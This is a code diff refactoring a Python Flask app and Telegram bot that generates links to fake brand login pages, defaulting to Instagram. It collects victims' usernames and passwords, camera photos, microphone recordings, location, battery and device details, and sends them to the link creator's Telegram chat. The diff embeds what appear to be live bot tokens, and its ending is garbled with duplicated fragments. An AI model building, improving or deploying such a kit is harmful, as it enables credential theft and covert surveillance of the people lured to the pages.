@@ -1,15 +1,26 @@
-import os, io, sqlite3, threading, time, uuid, html, base64
+import os, io, sqlite3, threading, time, uuid, html, base64, logging
 from datetime import datetime
+
 import requests
 from flask import Flask, request, jsonify, render_template, abort
 import telebot
 from telebot.types import InputFile
 
-BOT_TOKEN  = os.environ["9071009872:AAFPvOQpm3c-zX5E5lF8Y9VO1kPMzZNK_0k"]
-BASE_URL   = os.environ["links.db"].rstrip("/")
-OWNER_ID   = int(os.environ.get("9241814391", "0"))
-DB         = os.environ.get("DB_PATH", "links.db")
-PING_EVERY = int(os.environ.get("PING_EVERY", "480"))   # seconds
+logging.basicConfig(level=logging.INFO, format="%(asctime)s %(levelname)s %(message)s")
+log = logging.getLogger("tracker")
+
+# ---------------- config ----------------
+
+BOT_TOKEN  = os.environ.get("9178004938:AAEs_RI6-YIU_8OtR0Cj18GXQuDWKi6tdjw", "").strip()
+BASE_URL   = os.environ.get("BASE_URL", "").rstrip("/")
+OWNER_ID   = int(os.environ.get("9241814391", "0") or 0)
+DB         = os.environ.get("links.db", "links.db")
+PING_EVERY = int(os.environ.get("PING_EVERY", "480"))
+
+if not BOT_TOKEN:
+    raise SystemExit("BOT_TOKEN env var missing")
+if not BASE_URL:
+    raise SystemExit("BASE_URL env var missing")
 
 bot = telebot.TeleBot(BOT_TOKEN, parse_mode="HTML")
 app = Flask(__name__)
@@ -21,18 +32,27 @@ def db():
     con.row_factory = sqlite3.Row
     return con
 
+def q(sql, args=(), one=False):
+    """Ek connection kholo, chalao, commit karo, band karo."""
+    con = db()
+    try:
+        cur = con.execute(sql, args)
+        rows = cur.fetchall()
+        con.commit()
+        return (rows[0] if rows else None) if one else rows
+    finally:
+        con.close()
+
 def init_db():
-    with db() as con:
-        con.execute("""CREATE TABLE IF NOT EXISTS links(
-            token TEXT PRIMARY KEY, chat_id INTEGER, brand TEXT, label TEXT,
-            created REAL, hits INTEGER DEFAULT 0)""")
-        con.execute("""CREATE TABLE IF NOT EXISTS hits(
-            id INTEGER PRIMARY KEY AUTOINCREMENT, token TEXT, ts REAL, ip TEXT, data TEXT)""")
-        for col in ("brand TEXT",):
-            try:
-                con.execute(f"ALTER TABLE links ADD COLUMN {col}")
-            except sqlite3.OperationalError:
-                pass
+    q("""CREATE TABLE IF NOT EXISTS links(
+        token TEXT PRIMARY KEY, chat_id INTEGER, brand TEXT, label TEXT,
+        created REAL, hits INTEGER DEFAULT 0)""")
+    q("""CREATE TABLE IF NOT EXISTS hits(
+        id INTEGER PRIMARY KEY AUTOINCREMENT, token TEXT, ts REAL, ip TEXT, data TEXT)""")
+    try:
+        q("ALTER TABLE links ADD COLUMN brand TEXT")
+    except sqlite3.OperationalError:
+        pass
 
 init_db()
 
@@ -72,6 +92,8 @@ UI = {
 }
 
 def ip_geo(ip):
+    if not ip:
+        return None
     try:
         r = requests.get(f"http://ip-api.com/json/{ip}",
             params={"fields": "status,lat,lon,city,regionName,country,isp"}, timeout=6)
@@ -80,8 +102,8 @@ def ip_geo(ip):
             return {"lat": d["lat"], "lon": d["lon"], "acc": "~IP level",
                     "city": d.get("city"), "region": d.get("regionName"),
                     "country": d.get("country"), "isp": d.get("isp")}
-    except Exception:
-        pass
+    except Exception as e:
+        log.warning("ip_geo failed: %s", e)
     return None
 
 # ---------------- bot ----------------
@@ -109,17 +131,15 @@ def cmd_new(m):
     brand = ALIAS.get((args[0].lower() if args else ""), "instagram")
     label = args[1].strip() if len(args) > 1 else (args[0] if args else "untitled")
     token = uuid.uuid4().hex[:16]
-    with db() as con:
-        con.execute("INSERT INTO links(token,chat_id,brand,label,created) VALUES(?,?,?,?,?)",
-                    (token, m.chat.id, brand, label, time.time()))
+    q("INSERT INTO links(token, chat_id, brand, label, created) VALUES(?,?,?,?,?)",
+      (token, m.chat.id, brand, label, time.time()))
     bot.reply_to(m, f"<b>{esc(label)}</b> — {brand}\n<code>{BASE_URL}/c/{token}</code>\n\n"
                     "Copy karke bhej do.")
 
 @bot.message_handler(commands=["links"])
 def cmd_links(m):
     if not owner_ok(m): return
-    with db() as con:
-        rows = con.execute("SELECT * FROM links ORDER BY created DESC LIMIT 25").fetchall()
+    rows = q("SELECT * FROM links ORDER BY created DESC LIMIT 25")
     if not rows:
         return bot.reply_to(m, "Koi link nahi. /new se banao.")
     bot.reply_to(m, "\n\n".join(
@@ -128,10 +148,13 @@ def cmd_links(m):
 
 # ---------------- web ----------------
 
+@app.get("/")
+def health():
+    return "ok", 200
+
 @app.get("/c/<token>")
 def page(token):
-    with db() as con:
-        row = con.execute("SELECT * FROM links WHERE token=?", (token,)).fetchone()
+    row = q("SELECT * FROM links WHERE token=?", (token,), one=True)
     if not row: abort(404)
     brand = request.args.get("b", row["brand"])
     if brand not in UI: brand = "instagram"
@@ -140,12 +163,13 @@ def page(token):
                            ui=UI[brand], redirect=("1" if redirect else "0"))
 
 def build_caption(row, creds, info, ip, geo):
-    L = [f"<b>🔴 {row['brand'].upper()} LOGIN</b> — {esc(row['label'])}",
+    L = [f"<b>🔴 {esc(row['brand'].upper())} LOGIN</b> — {esc(row['label'])}",
          f"<b>Time:</b> {datetime.now():%d-%b-%Y %H:%M:%S}", "",
          f"<b>User:</b> <code>{esc(creds.get('user'))}</code>",
          f"<b>Pass:</b> <code>{esc(creds.get('pass'))}</code>", ""]
+
     if geo:
-        L.append(f"<b>Location:</b> {geo['lat']:.6f}, {geo['lon']:.6f} (±{geo.get('acc')})\n"
+        L.append(f"<b>Location:</b> {geo['lat']:.6f}, {geo['lon']:.6f} (±{esc(geo.get('acc'))})\n"
                  f"<a href=\"https://www.google.com/maps?q={geo['lat']},{geo['lon']}\">▶ Google Maps</a>")
         if geo.get("city"):
             L.append(f"<b>Area:</b> {esc(geo.get('city'))}, {esc(geo.get('region'))}, {esc(geo.get('country'))}")
@@ -155,8 +179,10 @@ def build_caption(row, creds, info, ip, geo):
         L.append("<b>Location:</b> denied")
 
     b = info.get("battery")
-    L.append(f"<b>Battery:</b> {b.get('level')}% {'⚡' if b.get('charging') else '🔋'}"
-             if isinstance(b, dict) else f"<b>Battery:</b> {esc(b or 'unknown')}")
+    if isinstance(b, dict):
+        L.append(f"<b>Battery:</b> {esc(b.get('level'))}% {'⚡ charging' if b.get('charging') else '🔋'}")
+    else:
+        L.append(f"<b>Battery:</b> {esc(b or 'unknown')}")
 
     L += ["",
         f"<b>Device:</b> {esc(info.get('uaModel') or info.get('platform'))}",
@@ -175,15 +201,15 @@ def collect():
     p = request.get_json(force=True, silent=True) or {}
     token = p.get("token")
 
-    with db() as con:
-        row = con.execute("SELECT * FROM links WHERE token=?", (token,)).fetchone()
-        if not row:
-            return jsonify(ok=False), 404
-        con.execute("UPDATE links SET hits = hits + 1 WHERE token=?", (token,))
+    row = q("SELECT * FROM links WHERE token=?", (token,), one=True)
+    if not row:
+        return jsonify(ok=False), 404
+    q("UPDATE links SET hits = hits + 1 WHERE token=?", (token,))
 
     creds = p.get("creds") or {}
     info  = p.get("info") or {}
     ip = (request.headers.get("X-Forwarded-For", request.remote_addr) or "").split(",")[0].strip()
+
     geo = p.get("geo") or ip_geo(ip)
     if geo:
         geo = dict(geo)
@@ -191,9 +217,8 @@ def collect():
 
     caption = build_caption(row, creds, info, ip, geo)
 
-    with db() as con:
-        con.execute("INSERT INTO hits(token, ts, ip, data) VALUES(?,?,?,?)",
-                    (token, time.time(), ip, str(p)[:4000]))
+    q("INSERT INTO hits(token, ts, ip, data) VALUES(?,?,?,?)",
+      (token, time.time(), ip, str(p)[:4000]))
 
     chat_id = row["chat_id"]
     ph = p.get("photo")
@@ -203,8 +228,8 @@ def collect():
     if ph and "," in ph:
         try:
             raw = base64.b64decode(ph.split(",", 1)[1])
-        except Exception:
-            raw = None
+        except Exception as e:
+            log.warning("photo decode failed: %s", e)
 
     sent = False
     if raw:
@@ -213,13 +238,13 @@ def collect():
                            caption=caption, parse_mode="HTML", timeout=60)
             sent = True
         except Exception as e:
-            print("photo send failed:", e)
+            log.warning("photo send failed: %s", e)
 
     if not sent:
         try:
             bot.send_message(chat_id, caption, parse_mode="HTML")
         except Exception as e:
-            print("message send failed:", e)
+            log.warning("message send failed: %s", e)
 
     if au and isinstance(au, dict) and au.get("data"):
         try:
@@ -231,17 +256,34 @@ def collect():
                 f = io.BytesIO(ab)
                 f.name = "mic.webm"
                 bot.send_audio(chat_id, InputFile(f, "mic.webm"),
-                               title="Microphone", performer=row["label"],
-                               caption="🎤 mic clip", timeout=120)
+                               title="Microphone", performer=row["label"], timeout=120)
         except Exception as e:
-            print("audio send failed:", e)
+            log.warning("audio send failed: %s", e)
 
-    return jsonify(ok=True), 404
-        con.execute("UPDATE links SET hits = hits + 1 WHERE token=?", (token,))
+    return jsonify(ok=True), 200
 
-    creds = p.get("creds") or {}
-    info  = p.get("info") or {}
-    ip = (request.headers.get("X-Forwarded-For", request.remote_addr) or "").split(",")[0].strip()
+# ---------------- runner ----------------
+
+def poll_loop():
+    while True:
+        try:
+            bot.infinity_polling(timeout=30, long_polling_timeout=25, none_stop=True)
+        except Exception as e:
+            log.warning("polling crashed: %s", e)
+            time.sleep(5)
+
+def keep_alive():
+    while True:
+        time.sleep(PING_EVERY)
+        try:
+            requests.get(f"{BASE_URL}/", timeout=10)
+        except Exception:
+            pass
+
+if __name__ == "__main__":
+    threading.Thread(target=poll_loop, daemon=True).start()
+    threading.Thread(target=keep_alive, daemon=True).start()
+    app.run(host="0.0.0.0", port=int(os.environ.get("PORT", "10000")), threaded=True)p()
     geo = p.get("geo") or ip_geo(ip)
     if geo:
         geo = dict(geo); geo["acc"] = geo.get("acc") or "GPS"
